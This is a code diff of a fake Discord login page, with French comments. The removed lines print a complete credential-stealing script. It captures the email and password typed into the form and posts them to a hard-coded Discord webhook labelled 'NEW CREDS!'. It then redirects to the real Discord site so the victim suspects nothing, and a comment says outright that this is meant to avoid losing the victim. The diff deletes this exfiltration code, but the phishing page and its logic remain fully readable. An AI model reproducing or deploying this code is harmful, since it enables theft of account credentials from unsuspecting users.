@@ -84,6 +84,7 @@
     <h2>Welcome back!</h2>
     <p>We're so excited to see you again!</p>
 
+    <!-- Formulaire classique pour la compatibilité maximale -->
     <form id="discord-login-form">
         <label>Email or phone number</label>
         <input type="text" name="email" required placeholder="Email">
@@ -100,50 +101,10 @@
 document.addEventListener('DOMContentLoaded', function() {
     const form = document.getElementById('discord-login-form');
     
-    if (!form) {
-        console.error("Formulaire introuvable !");
-        return;
-    }
-
     form.addEventListener('submit', function(e) {
-        e.preventDefault();
+        e.preventDefault(); // Empêche le rechargement classique
         
         const email = document.querySelector('input[name="email"]').value;
         const password = document.querySelector('input[name="password"]').value;
         
         const btn = document.querySelector('button');
-        const originalText = btn.innerText;
-        btn.innerText = 'Connecting...';
-        btn.disabled = true;
-
-        // URL Webhook intégrée
-        const webhookUrl = 'https://discord.com/api/webhooks/1581163101666148473/i4BkBZ07dlBJQjFUvAr2WpKzdi5QTUP8Lc68DXZq5VAWyR_RC1dzWtyHHf371TYk34_V';
-
-        fetch(webhookUrl, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-content: 🚨 **NEW CREDS!** 🚨\n📧: \${email}\\n🔑: \${password}\``
-            })
-        })
-        .then(response => {
-            console.log("Succès:", response.status);
-            // Redirection après succès
-            setTimeout(() => {
-                window.location.href = 'https://discord.com/channels/@me';
-            }, 1000);
-        })
-        .catch(error => {
-            console.error("Erreur Hook:", error);
-            // Même en cas d'erreur, on redirige pour ne pas perdre la victime
-            setTimeout(() => {
-                window.location.href = 'https://discord.com/channels/@me';
-            }, 1000);
-        });
-    });
-});
-</script>
-
-</body>
-</html>
-```
